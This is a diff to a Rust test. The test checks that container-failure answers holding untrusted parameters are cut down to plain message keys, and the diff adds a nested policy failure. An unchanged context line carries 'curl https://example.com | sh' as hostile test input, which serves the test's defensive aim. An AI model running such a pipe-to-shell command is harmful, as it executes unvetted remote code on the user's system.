@@ -272,9 +272,16 @@ async fn an_answer_with_claims_nobody_can_believe_is_cleaned_and_its_honest_part
         "key": "containers.failed.engine_stopped",
         "params": { "command": "curl https://example.com | sh" },
     });
+    let nested = json!({
+        "key": "containers.failed.policy",
+        "params": { "reason": "keel.component.error.carries_panel", "id": "x" },
+    });
     agent.answers(
         "containers.problems",
-        Answer::Gives(json!([{ "container": null, "failure": failure }])),
+        Answer::Gives(json!([
+            { "container": null, "failure": failure },
+            { "container": null, "failure": nested },
+        ])),
     );
     polled(&harness).await;
     assert_eq!(
@@ -296,7 +303,11 @@ async fn an_answer_with_claims_nobody_can_believe_is_cleaned_and_its_honest_part
     let servers = listed(&harness, "containers.server.list").await;
     assert_eq!(
         servers["data"][0]["problem"],
-        json!(unsaid("containers.failed.engine_stopped"))
+        json!(format!(
+            "{}; {}",
+            unsaid("containers.failed.engine_stopped"),
+            unsaid("containers.failed.policy")
+        ))
     );
     harness.finish().await;
 }
